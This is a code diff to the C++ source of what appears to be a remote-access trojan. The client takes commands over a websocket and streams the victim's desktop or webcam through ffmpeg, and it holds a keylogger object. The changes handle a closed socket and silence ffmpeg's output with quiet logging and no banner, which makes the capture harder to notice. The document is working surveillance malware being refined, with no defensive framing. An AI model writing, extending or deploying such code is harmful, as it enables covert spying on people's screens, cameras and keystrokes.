@@ -27,12 +27,16 @@ int main() {
     std::shared_ptr<KeyLogger> keylogger_ptr = nullptr;
     while (true) {
         boost::beast::flat_buffer buffer;
-        ws->read(buffer);
+        boost::system::error_code ec;
+
+        ws->read(buffer, ec);
+
+        if (ec == boost::beast::websocket::error::closed) break;
         
         std::string response = boost::beast::buffers_to_string(buffer.data());
         
         if (response == "screenshot") {
-            std::string command = "ffmpeg -f gdigrab -i desktop -f mpegts -codec:v mpeg1video -";
+            std::string command = "ffmpeg -loglevel quiet -hide_banner -f gdigrab -i desktop -f mpegts -codec:v mpeg1video -";
             stream_ptr = std::make_shared<Stream>(ws);
             stream_ptr->screenshot();
             std::thread([stream_ptr, command]() {
@@ -40,14 +44,14 @@ int main() {
             }).detach();
         }
         if (response == "screen start") {
-            std::string command = "ffmpeg -f gdigrab -i desktop -f mpegts -codec:v mpeg1video -";
+            std::string command = "ffmpeg -loglevel quiet -hide_banner -f gdigrab -i desktop -f mpegts -codec:v mpeg1video -";
             stream_ptr = std::make_shared<Stream>(ws);
             std::thread([stream_ptr, command]() {
                 stream_ptr->stream_start(command);
             }).detach();
         }
         else if (response == "webcam start") {
-            std::string command = "ffmpeg -f dshow -i video=\"Integrated Camera\" -f mpegts -codec:v mpeg1video -";
+            std::string command = "ffmpeg -loglevel quiet -hide_banner -f dshow -i video=\"Integrated Camera\" -f mpegts -codec:v mpeg1video -";
             stream_ptr = std::make_shared<Stream>(ws);
             std::thread([stream_ptr, command]() {
                 stream_ptr->stream_start(command);
